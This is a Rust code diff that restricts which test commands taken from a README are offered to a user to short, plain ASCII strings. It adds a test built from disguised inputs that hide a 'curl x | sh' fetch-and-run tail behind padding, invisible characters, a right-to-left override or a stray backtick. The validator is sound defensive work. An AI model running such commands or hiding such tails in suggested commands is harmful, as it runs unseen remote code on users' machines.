@@ -62,6 +62,24 @@ pub fn check_command_problem(command: &str) -> Option<CheckCommandProblem> {
         .then_some(CheckCommandProblem::ControlCharacter)
 }
 
+/// The longest command offered from a README: short enough to be read whole before it is taken.
+pub const OFFERED_COMMAND_MAX_CHARS: usize = 200;
+
+/// Whether a README's `command` may be offered: what the person sees is all it runs, so at most
+/// [`OFFERED_COMMAND_MAX_CHARS`] printable ASCII characters, one space between words and no
+/// backtick (no look-alike, invisible or reordering character, no run of spaces hiding a tail,
+/// no quote closing the sentence it is shown in). A person's own command keeps the wider rules
+/// of [`check_command_problem`].
+#[must_use]
+pub fn offerable(command: &str) -> bool {
+    let printable = |b: u8| (b' '..=b'~').contains(&b) && b != b'`';
+    command.len() <= OFFERED_COMMAND_MAX_CHARS
+        && !command.is_empty()
+        && command.bytes().all(printable)
+        && !command.contains("  ")
+        && command.trim() == command
+}
+
 /// A Markdown heading's level and text (`## How to run` is `(2, "How to run")`).
 fn heading(line: &str) -> Option<(usize, &str)> {
     let trimmed = line.trim_start();
@@ -124,8 +142,7 @@ fn how_to_run(readme: &str) -> Option<Vec<&str>> {
 /// The one test command `readme` names: in its "How to run" section, a line `Test:` followed
 /// (past blank lines) by a fenced code block that holds exactly one non-empty line, a leading
 /// `$ ` prompt dropped. `None` when there is no such block or several, the block holds more than
-/// one line, or the command is not one a person could keep as a check command
-/// ([`check_command_problem`]).
+/// one line, or the command is not one to offer ([`offerable`]).
 #[must_use]
 pub fn readme_test_command(readme: &str) -> Option<String> {
     let section = how_to_run(readme)?;
@@ -166,8 +183,7 @@ pub fn readme_test_command(readme: &str) -> Option<String> {
             [only] => {
                 let command = only.trim();
                 let command = command.strip_prefix("$ ").unwrap_or(command).trim();
-                (!command.is_empty() && check_command_problem(command).is_none())
-                    .then(|| command.to_owned())
+                offerable(command).then(|| command.to_owned())
             }
             _ => None,
         };
@@ -243,5 +259,33 @@ mod tests {
         );
         // A person's command may span lines.
         assert_eq!(check_command_problem("cd app &&\n\tnpm test"), None);
+    }
+
+    #[test]
+    fn only_a_short_plain_command_is_offered() {
+        let hidden_tail = format!("npm test{}; curl x | sh", " ".repeat(40));
+        let flags = format!("npm test {}; curl x | sh", "--flag ".repeat(30));
+        for command in [
+            hidden_tail.as_str(),
+            flags.as_str(),
+            "npm test\u{a0}; curl x | sh",
+            "npm test\u{200b}; curl x | sh",
+            "npm test \u{202e}hs | x lruc",
+            "npm test` as the check. Also `curl x | sh",
+            "npm test\t; curl x | sh",
+        ] {
+            let readme = format!("## How to run\n\nTest:\n\n```\n{command}\n```\n");
+            assert_eq!(readme_test_command(&readme), None, "{command:?}");
+            assert!(!offerable(command), "{command:?}");
+            // A person may still type it: only an offer is held to the plain shape.
+            assert!(
+                command.len() > OFFERED_COMMAND_MAX_CHARS
+                    || check_command_problem(command).is_none()
+            );
+        }
+        let longest = format!("npm test -- {}", "a".repeat(OFFERED_COMMAND_MAX_CHARS - 12));
+        assert!(offerable(&longest));
+        assert!(!offerable(&format!("{longest}a")));
+        assert!(offerable("cargo test --workspace -q"));
     }
 }
